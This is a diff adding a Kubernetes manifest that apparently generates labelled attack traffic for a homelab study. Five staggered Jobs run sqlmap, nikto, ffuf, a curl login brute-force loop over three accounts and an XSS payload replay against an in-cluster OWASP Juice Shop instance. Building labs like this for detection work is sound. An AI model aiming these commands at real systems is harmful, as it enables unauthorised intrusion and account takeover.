@@ -1,0 +1,350 @@
+# Run G (g1): all five attack tools staggered over ~20 min (P5 run protocol,
+# docs/runbook-runs.md). Each tool is its own Job with its own source label and its own
+# count line, so the capture's completeness check works per tool exactly as in runs B-F.
+# The stagger is a sleep at the start of each Job: sqlmap +0 s, nikto +3 min, ffuf +6 min,
+# login +9 min, xss-replay +12 min. trafficgen runs the full 20 min around them.
+# Tool args are the same as in b1/c1/d1/e1/f1 (including the measured deviations:
+# sqlmap BEUS, nikto hostAliases + -Display V).
+apiVersion: batch/v1
+kind: Job
+metadata:
+  name: sqlmap-g1
+  labels:
+    run: g1
+    source: sqlmap
+  annotations:
+    argocd.argoproj.io/sync-wave: "1"
+spec:
+  backoffLimit: 0
+  activeDeadlineSeconds: 900
+  template:
+    metadata:
+      labels:
+        run: g1
+        source: sqlmap
+        role: traffic-source
+    spec:
+      restartPolicy: Never
+      automountServiceAccountToken: false
+      enableServiceLinks: false
+      securityContext:
+        runAsNonRoot: true
+        runAsUser: 10001
+        runAsGroup: 10001
+        seccompProfile:
+          type: RuntimeDefault
+      containers:
+        - name: sqlmap
+          image: ghcr.io/ivanwe2/underattack-attack-tools:2afdc781b21d206e99aa2c21848c9af2eab67a50@sha256:de3fa26f4edf25f6d88d5e22f1f0dfc572aee22a3c4096c86458e1c08e014b0a
+          env:
+            - name: TARGET
+              value: http://traefik-lab.kube-system.svc.cluster.local:8100
+          command: [sh, -c]
+          args:
+            - |
+              timeout 840 sqlmap \
+                -u "$TARGET/rest/products/search?q=test" \
+                --batch --threads 1 --delay 1 \
+                --technique=BEUS --level=2 --risk=1 \
+                -H "Host: juice-shop.homelab.internal" \
+                -t /tmp/traffic.txt --flush-session
+              status=$?
+              [ "$status" -eq 124 ] && status=0
+              n=$(grep -cE '^HTTP request \[#[0-9]+\]:' /tmp/traffic.txt 2>/dev/null); n=${n:-0}
+              echo "reported $n"
+              exit "$status"
+          securityContext:
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            capabilities:
+              drop: [ALL]
+          volumeMounts:
+            - name: tmp
+              mountPath: /tmp
+          resources:
+            requests:
+              cpu: 50m
+              memory: 64Mi
+            limits:
+              memory: 256Mi
+      volumes:
+        - name: tmp
+          emptyDir:
+            sizeLimit: 64Mi
+---
+apiVersion: batch/v1
+kind: Job
+metadata:
+  name: nikto-g1
+  labels:
+    run: g1
+    source: nikto
+  annotations:
+    argocd.argoproj.io/sync-wave: "1"
+spec:
+  backoffLimit: 0
+  activeDeadlineSeconds: 900
+  template:
+    metadata:
+      labels:
+        run: g1
+        source: nikto
+        role: traffic-source
+    spec:
+      restartPolicy: Never
+      automountServiceAccountToken: false
+      enableServiceLinks: false
+      # traefik-lab's ClusterIP as of 2026-12-17 (same as runs/c1).
+      hostAliases:
+        - ip: "10.43.37.117"
+          hostnames:
+            - "juice-shop.homelab.internal"
+      securityContext:
+        runAsNonRoot: true
+        runAsUser: 10001
+        runAsGroup: 10001
+        seccompProfile:
+          type: RuntimeDefault
+      containers:
+        - name: nikto
+          image: ghcr.io/ivanwe2/underattack-attack-tools:2afdc781b21d206e99aa2c21848c9af2eab67a50@sha256:de3fa26f4edf25f6d88d5e22f1f0dfc572aee22a3c4096c86458e1c08e014b0a
+          command: [sh, -c]
+          args:
+            - |
+              sleep 180                       # stagger: nikto starts 3 min in
+              code=$(curl -s -o /dev/null -w "%{http_code}" \
+                "http://juice-shop.homelab.internal:8100/rest/admin/application-version")
+              [ "$code" = "200" ] || { echo "precheck failed: status $code"; exit 1; }
+              timeout 600 nikto -h juice-shop.homelab.internal -p 8100 -Display V \
+                -Pause 1 -maxtime 540
+              status=$?
+              [ "$status" -eq 124 ] && status=0
+              exit "$status"
+          securityContext:
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            capabilities:
+              drop: [ALL]
+          volumeMounts:
+            - name: tmp
+              mountPath: /tmp
+          resources:
+            requests:
+              cpu: 50m
+              memory: 64Mi
+            limits:
+              memory: 256Mi
+      volumes:
+        - name: tmp
+          emptyDir:
+            sizeLimit: 64Mi
+---
+apiVersion: batch/v1
+kind: Job
+metadata:
+  name: ffuf-g1
+  labels:
+    run: g1
+    source: ffuf
+  annotations:
+    argocd.argoproj.io/sync-wave: "1"
+spec:
+  backoffLimit: 0
+  activeDeadlineSeconds: 1000
+  template:
+    metadata:
+      labels:
+        run: g1
+        source: ffuf
+        role: traffic-source
+    spec:
+      restartPolicy: Never
+      automountServiceAccountToken: false
+      enableServiceLinks: false
+      securityContext:
+        runAsNonRoot: true
+        runAsUser: 10001
+        runAsGroup: 10001
+        seccompProfile:
+          type: RuntimeDefault
+      containers:
+        - name: ffuf
+          image: ghcr.io/ivanwe2/underattack-attack-tools:2afdc781b21d206e99aa2c21848c9af2eab67a50@sha256:de3fa26f4edf25f6d88d5e22f1f0dfc572aee22a3c4096c86458e1c08e014b0a
+          env:
+            - name: TARGET
+              value: http://traefik-lab.kube-system.svc.cluster.local:8100
+          command: [sh, -c]
+          args:
+            - |
+              sleep 360                       # stagger: ffuf starts 6 min in
+              timeout 540 ffuf -u "$TARGET/FUZZ" -H "Host: juice-shop.homelab.internal" \
+                -w /lists/common.txt -rate 20 -t 2 -mc all -o /tmp/ffuf.json -of json
+              status=$?
+              [ "$status" -eq 124 ] && status=0
+              # count results by their "input" key: the JSON carries exactly one extra "status"
+              # key outside the results, so grepping "status": overcounts by 1 (measured in d1:
+              # reported 4753 vs the wordlist's 4752, all 4752 captured)
+              n=$(grep -o '"input":' /tmp/ffuf.json 2>/dev/null | wc -l); n=${n:-0}
+              echo "reported $n"
+              exit "$status"
+          securityContext:
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            capabilities:
+              drop: [ALL]
+          volumeMounts:
+            - name: tmp
+              mountPath: /tmp
+          resources:
+            requests:
+              cpu: 50m
+              memory: 64Mi
+            limits:
+              memory: 256Mi
+      volumes:
+        - name: tmp
+          emptyDir:
+            sizeLimit: 64Mi
+---
+apiVersion: batch/v1
+kind: Job
+metadata:
+  name: login-g1
+  labels:
+    run: g1
+    source: hydra
+  annotations:
+    argocd.argoproj.io/sync-wave: "1"
+spec:
+  backoffLimit: 0
+  activeDeadlineSeconds: 1500
+  template:
+    metadata:
+      labels:
+        run: g1
+        source: hydra
+        role: traffic-source
+    spec:
+      restartPolicy: Never
+      automountServiceAccountToken: false
+      enableServiceLinks: false
+      securityContext:
+        runAsNonRoot: true
+        runAsUser: 10001
+        runAsGroup: 10001
+        seccompProfile:
+          type: RuntimeDefault
+      containers:
+        - name: login
+          image: ghcr.io/ivanwe2/underattack-attack-tools:2afdc781b21d206e99aa2c21848c9af2eab67a50@sha256:de3fa26f4edf25f6d88d5e22f1f0dfc572aee22a3c4096c86458e1c08e014b0a
+          env:
+            - name: TARGET
+              value: http://traefik-lab.kube-system.svc.cluster.local:8100
+          command: [sh, -c]
+          args:
+            - |
+              sleep 540                       # stagger: login starts 9 min in
+              H="Host: juice-shop.homelab.internal"
+              users="admin@juice-sh.op jim@juice-sh.op bender@juice-sh.op"
+              timeout 840 sh -c '
+                head -n 50 /lists/xato-net-10-million-passwords-1000.txt | while read -r pw; do
+                  for u in '"$users"'; do
+                    code=$(curl -s -o /dev/null -w "%{http_code}" -H "'"$H"'" \
+                      -H "Content-Type: application/json" \
+                      --data "{\"email\":\"$u\",\"password\":\"$pw\"}" \
+                      "$TARGET/rest/user/login")
+                    echo "status $code"
+                    sleep 1
+                  done
+                done'
+              s=$?
+              [ "$s" -eq 124 ] && s=0
+              exit "$s"
+          securityContext:
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            capabilities:
+              drop: [ALL]
+          volumeMounts:
+            - name: tmp
+              mountPath: /tmp
+          resources:
+            requests:
+              cpu: 50m
+              memory: 64Mi
+            limits:
+              memory: 256Mi
+      volumes:
+        - name: tmp
+          emptyDir:
+            sizeLimit: 64Mi
+---
+apiVersion: batch/v1
+kind: Job
+metadata:
+  name: xss-g1
+  labels:
+    run: g1
+    source: xss-replay
+  annotations:
+    argocd.argoproj.io/sync-wave: "1"
+spec:
+  backoffLimit: 0
+  activeDeadlineSeconds: 1400
+  template:
+    metadata:
+      labels:
+        run: g1
+        source: xss-replay
+        role: traffic-source
+    spec:
+      restartPolicy: Never
+      automountServiceAccountToken: false
+      enableServiceLinks: false
+      securityContext:
+        runAsNonRoot: true
+        runAsUser: 10001
+        runAsGroup: 10001
+        seccompProfile:
+          type: RuntimeDefault
+      containers:
+        - name: xss
+          image: ghcr.io/ivanwe2/underattack-attack-tools:2afdc781b21d206e99aa2c21848c9af2eab67a50@sha256:de3fa26f4edf25f6d88d5e22f1f0dfc572aee22a3c4096c86458e1c08e014b0a
+          env:
+            - name: TARGET
+              value: http://traefik-lab.kube-system.svc.cluster.local:8100
+          command: [sh, -c]
+          args:
+            - |
+              sleep 720                       # stagger: xss-replay starts 12 min in
+              H="Host: juice-shop.homelab.internal"
+              timeout 540 sh -c '
+                while read -r payload; do
+                  [ -z "$payload" ] && continue
+                  code=$(curl -s -o /dev/null -w "%{http_code}" -G -H "'"$H"'" \
+                    --data-urlencode "q=$payload" \
+                    "$TARGET/rest/products/search")
+                  echo "status $code"
+                  sleep 1
+                done < /lists/XSS-Jhaddix.txt'
+              s=$?
+              [ "$s" -eq 124 ] && s=0
+              exit "$s"
+          securityContext:
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            capabilities:
+              drop: [ALL]
+          volumeMounts:
+            - name: tmp
+              mountPath: /tmp
+          resources:
+            requests:
+              cpu: 50m
+              memory: 64Mi
+            limits:
+              memory: 256Mi
+      volumes:
+        - name: tmp
+          emptyDir:
+            sizeLimit: 64Mi
